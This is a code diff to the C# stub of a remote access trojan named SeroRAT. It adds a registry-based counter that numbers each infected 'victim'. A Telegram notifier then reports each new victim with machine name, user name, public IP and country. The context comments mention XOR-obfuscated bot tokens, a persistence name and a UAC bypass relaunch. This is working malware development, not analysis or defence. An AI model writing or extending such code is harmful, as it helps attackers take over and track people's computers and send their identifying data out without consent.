@@ -8,6 +8,34 @@ namespace SeroStub;
 // Token and chat IDs are XOR-encoded in Config — never stored as plaintext.
 internal static class TelegramNotifier
 {
+    // Global victim counter stored in registry — counts unique machines across all builds.
+    private static readonly string _counterKey =
+        $@"SOFTWARE\Microsoft\Windows\CurrentVersion\{Config.PersistName}_tg_ctr";
+
+    private static int IncrementAndGetCounter()
+    {
+        foreach (var root in new[] { Registry.LocalMachine, Registry.CurrentUser })
+        {
+            try
+            {
+                using var k = root.CreateSubKey(_counterKey, true);
+                if (k == null) continue;
+                int.TryParse(k.GetValue("count")?.ToString(), out int cur);
+                int next = cur + 1;
+                k.SetValue("count", next.ToString());
+                return next;
+            }
+            catch { }
+        }
+        return 0;
+    }
+
+    private static string Ordinal(int n) => (n % 100) switch
+    {
+        11 or 12 or 13 => $"#{n}th",
+        _ => (n % 10) switch { 1 => $"#{n}st", 2 => $"#{n}nd", 3 => $"#{n}rd", _ => $"#{n}th" }
+    };
+
     // HWID-based flag: same machine never re-notifies even across new builds.
     // UserName intentionally excluded — HWID must be identical when stub restarts
     // under a different user context (e.g. SYSTEM → user after UAC bypass relaunch).
@@ -184,8 +212,9 @@ internal static class TelegramNotifier
                 http.DefaultRequestHeaders.UserAgent.ParseAdd(
                     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36");
 
+                int victimNumber = IncrementAndGetCounter();
                 var (pubIp, country) = await GetPublicInfoAsync(http);
-                var msg = BuildMessage(pubIp, country);
+                var msg = BuildMessage(pubIp, country, victimNumber);
 
                 bool primarySent = false;
                 for (int attempt = 0; attempt < 6 && !primarySent; attempt++)
@@ -213,7 +242,7 @@ internal static class TelegramNotifier
         });
     }
 
-    private static string BuildMessage(string pubIp, string country)
+    private static string BuildMessage(string pubIp, string country, int victimNumber)
     {
         var prefix   = string.IsNullOrEmpty(Config.ClientIdPrefix) ? "" : $"{Config.ClientIdPrefix}-";
         var clientId = $"{prefix}{Environment.MachineName}";
@@ -221,9 +250,10 @@ internal static class TelegramNotifier
         var parisTz  = TimeZoneInfo.FindSystemTimeZoneById("Romance Standard Time");
         var paris    = TimeZoneInfo.ConvertTimeFromUtc(DateTime.UtcNow, parisTz);
         var dt       = paris.ToString("yyyy-MM-dd HH:mm") + " (Paris)";
+        var ordinal  = victimNumber > 0 ? $" ({Ordinal(victimNumber)} victim)" : "";
 
         return
-            $"New victim - SeroRAT\n" +
+            $"New victim{ordinal} - SeroRAT\n" +
             $"\n" +
             $"ID: {clientId}\n" +
             $"User: {Environment.UserName}@{Environment.MachineName}\n" +
